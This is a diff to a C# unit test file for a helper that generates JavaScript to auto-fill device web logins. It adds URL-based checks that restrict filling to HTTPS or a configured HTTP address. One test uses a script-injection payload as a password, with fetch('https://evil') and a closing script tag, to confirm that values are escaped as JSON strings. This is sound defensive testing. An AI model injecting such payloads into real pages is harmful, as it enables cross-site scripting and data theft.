@@ -626,19 +626,34 @@ public sealed class WebLoginScriptTests
     public void Values_are_passed_as_json_strings_not_code()
     {
         const string password = "\"); fetch('https://evil'); (\"</script>";
-        var script = WebLoginScript.Fill("iDRAC.local", "admin", password);
+        var script = WebLoginScript.Fill("iDRAC.local", new Uri("https://idrac.local/"), "admin", password);
         Assert.DoesNotContain(password, script, StringComparison.Ordinal);
         Assert.Contains(System.Text.Json.JsonSerializer.Serialize(password), script, StringComparison.Ordinal);
-        Assert.EndsWith("(\"idrac.local\", \"admin\", " + System.Text.Json.JsonSerializer.Serialize(password) + ", true, \"\")", script, StringComparison.Ordinal);
+        Assert.EndsWith("(\"idrac.local\", \"admin\", " + System.Text.Json.JsonSerializer.Serialize(password) + ", true, \"\", \"\")", script, StringComparison.Ordinal);
     }
 
     [Fact]
     public void Otp_code_is_passed_as_a_json_string() =>
-        Assert.EndsWith("(\"vcsa.iess.local\", \"root\", \"x\", true, \"123456\")", WebLoginScript.Fill("vcsa.iess.local", "root", "x", "123456"), StringComparison.Ordinal);
+        Assert.EndsWith("(\"vcsa.example.com\", \"root\", \"x\", true, \"123456\", \"\")",
+            WebLoginScript.Fill("vcsa.example.com", new Uri("https://vcsa.example.com/ui"), "root", "x", "123456"), StringComparison.Ordinal);
 
     [Fact]
     public void Detection_carries_no_credentials() =>
-        Assert.EndsWith("(\"fe80::1\", \"\", \"\", false, \"\")", WebLoginScript.Detect("[FE80::1]"), StringComparison.Ordinal);
+        Assert.EndsWith("(\"fe80::1\", \"\", \"\", false, \"\", \"http://[fe80::1]:8080\")",
+            WebLoginScript.Detect("[FE80::1]", new Uri("http://[FE80::1]:8080/login")), StringComparison.Ordinal);
+
+    [Theory]
+    [InlineData("https://192.0.2.10/", "https://192.0.2.10/login", true)]
+    [InlineData("https://192.0.2.10/", "https://192.0.2.10:8443/", true)]
+    [InlineData("http://192.0.2.10/", "https://192.0.2.10/", true)]
+    [InlineData("http://192.0.2.10/", "http://192.0.2.10/login", true)]
+    [InlineData("http://192.0.2.10:80/", "http://192.0.2.10/", true)]
+    [InlineData("http://Switch.example.com:8080/", "http://switch.example.com:8080/x", true)]
+    [InlineData("https://192.0.2.10/", "http://192.0.2.10/login", false)]
+    [InlineData("http://192.0.2.10/", "http://192.0.2.10:8080/", false)]
+    [InlineData("http://192.0.2.10/", "ftp://192.0.2.10/", false)]
+    public void Login_is_filled_only_over_https_or_the_configured_http_address(string home, string page, bool allowed) =>
+        Assert.Equal(allowed, WebLoginScript.SecurePage(new Uri(page), new Uri(home)));
 
     [Theory]
     [InlineData("\"both\"", WebLoginFill.Filled)]
